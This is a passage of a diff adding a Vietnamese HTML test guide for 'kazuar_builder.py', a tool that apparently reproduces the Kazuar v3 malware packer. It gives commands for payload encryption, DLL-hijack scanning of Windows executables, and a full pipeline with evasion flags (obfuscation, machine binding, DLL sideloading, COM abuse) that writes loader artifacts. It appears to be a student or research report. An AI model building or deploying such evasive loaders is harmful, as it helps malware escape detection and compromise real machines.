+<span class="cmd">python kazuar_builder.py multistage</span> -i ms_chain/ -o ms_chain_dec/ -m decrypt
+<span class="cmd">python</span> -c "
+for i in range(3):
+    a = open(f's{i}.bin','rb').read()
+    b = open(f'ms_chain_dec/stage_{i}.dec','rb').read()
+    print(f'Stage {i}: match={a==b}')
+"</code></pre>
+  <p><strong>Kết quả mong đợi:</strong> Tất cả stage match. Mode = <code>chained</code>.</p>
+</div>
+
+<!-- Test 9 -->
+<div class="test-section">
+  <h4><span class="test-num">9</span> DLL Hijack Analysis — Phân tích PE thật</h4>
+  <p class="test-purpose">Phân tích PE file và tìm DLL hijack candidates. Dùng bất kỳ EXE nào trên Windows.</p>
+
+<pre><code><span class="comment"># Phân tích notepad.exe</span>
+<span class="cmd">python kazuar_builder.py hijack</span> -i C:\Windows\notepad.exe
+
+<span class="comment"># Hoặc calc.exe</span>
+<span class="cmd">python kazuar_builder.py hijack</span> -i C:\Windows\System32\calc.exe</code></pre>
+  <p><strong>Kết quả mong đợi:</strong> Danh sách imported DLLs, candidates hijack (version.dll, dbghelp.dll…), risk level.</p>
+</div>
+
+<!-- Test 10 -->
+<div class="test-section">
+  <h4><span class="test-num">10</span> Key Derivation — Verify SHA256/MD5</h4>
+  <p class="test-purpose">Chứng minh key derivation giống Kazuar v3 (WingmitDiokonem = SHA256, StcmbecconRssbjecti = MD5).</p>
+
+<pre><code><span class="cmd">python</span> -c "
+import sys; sys.path.insert(0, '.')
+from kazuar_builder import derive_key, derive_iv
+import hashlib
+
+seed = '2337973361'
+key = derive_key(seed)
+iv = derive_iv(seed)
+
+print(f'Seed:    \"{seed}\"')
+print(f'AES Key: {key.hex()} ({len(key)*8}-bit)')
+print(f'AES IV:  {iv.hex()} ({len(iv)*8}-bit)')
+print(f'Key == SHA256(seed): {key == hashlib.sha256(seed.encode()).digest()}')
+print(f'IV  == MD5(seed):    {iv == hashlib.md5(seed.encode()).digest()}')
+"</code></pre>
+  <p><strong>Kết quả mong đợi:</strong> Key = SHA256 → <code>True</code>. IV = MD5 → <code>True</code>.</p>
+</div>
+
+<!-- Test 11 -->
+<div class="test-section">
+  <h4><span class="test-num">11</span> Full Pipeline — Tất cả flags cùng lúc</h4>
+  <p class="test-purpose">Test toàn bộ pipeline với tất cả evasion flags, verify roundtrip + generated artifacts.</p>
+
+<pre><code><span class="cmd">python</span> -c "
+import sys, os; sys.path.insert(0, '.')
+from kazuar_builder import *
+
+payload = b'Full pipeline test: ' + bytes(range(256))
+seed = 'full_test_seed'
+os.makedirs('full_test', exist_ok=True)
+
+packed, files = build_payload(
+    payload, seed, output_dir='full_test',
+    xor_obfuscation=True, anti_tamper=True,
+    machine_binding=True, string_obfuscation=True,
+    native_xor=True, dll_sideloading=True,
+    com_abuse=True, thread_execution=True,
+)
+
+unpacked = extract_payload(packed, seed, machine_binding=True)
+
+print(f'Payload:   {len(payload)} bytes')
+print(f'Packed:    {len(packed)} bytes')
+print(f'Unpacked:  {len(unpacked)} bytes')
+print(f'Roundtrip: {payload == unpacked}')
+print(f'Files:     {len(files)}')
+for f in files:
+    print(f'  {os.path.basename(f):30s} {os.path.getsize(f):>6} bytes')
+"</code></pre>
+  <p><strong>Kết quả mong đợi:</strong> <code>Roundtrip: True</code>. 4 artifact files.</p>
+</div>
+
+<!-- Cleanup -->
+<div class="test-section">
+  <h4><span class="test-num">12</span> Cleanup — Xóa file test</h4>
+  <p class="test-purpose">Dọn dẹp tất cả file test đã tạo.</p>
+
+<pre><code><span class="comment"># Windows (PowerShell)</span>
+Remove-Item -Recurse -Force test_output, ms_enc, ms_dec, ms_chain, ms_chain_dec, full_test -ErrorAction SilentlyContinue
+Remove-Item -Force test_payload.bin, test_encrypted.bin, test_decrypted.bin, tamper_test.bin, tamper_modified.bin, tamper_ok.bin, tamper_fail.bin, machine_bound.bin, machine_ok.bin, s0.bin, s1.bin, s2.bin -ErrorAction SilentlyContinue</code></pre>
+</div>
+
+<div class="card" style="margin-top: 48px; border-color: var(--accent);">
+  <h4>Ghi chú cho báo cáo</h4>
+  <p>Khi viết báo cáo, nên chụp screenshot output của mỗi test case. Mỗi test đều chạy độc lập. Các test đã cover:</p>
+  <ul style="margin-top: 8px; padding-left: 20px;">
+    <li><strong>Tính đúng đắn (correctness)</strong> — encrypt/decrypt roundtrip (Test 1, 11)</li>
+    <li><strong>Tính toàn vẹn (integrity)</strong> — anti-tamper detect tampering (Test 3)</li>
+    <li><strong>Tính ràng buộc (binding)</strong> — machine-specific decryption (Test 4)</li>
+    <li><strong>Tính che giấu (obfuscation)</strong> — string XOR + native XOR (Test 5, 6)</li>
+    <li><strong>Tính mô-đun (modularity)</strong> — multi-stage independent + chained (Test 7, 8)</li>
+    <li><strong>Tính ứng dụng (practical)</strong> — DLL hijack analysis trên PE thật (Test 9)</li>
+    <li><strong>Tính đầy đủ (completeness)</strong> — full pipeline tất cả flags (Test 11)</li>
+    <li><strong>Key derivation</strong> — verify SHA256/MD5 đúng spec Kazuar v3 (Test 10)</li>
+    <li><strong>Artifact generation</strong> — tạo file thật: C source, PS1, Python loader (Test 2)</li>
+  </ul>
+</div>
+
+</div>
+</body>
+</html>
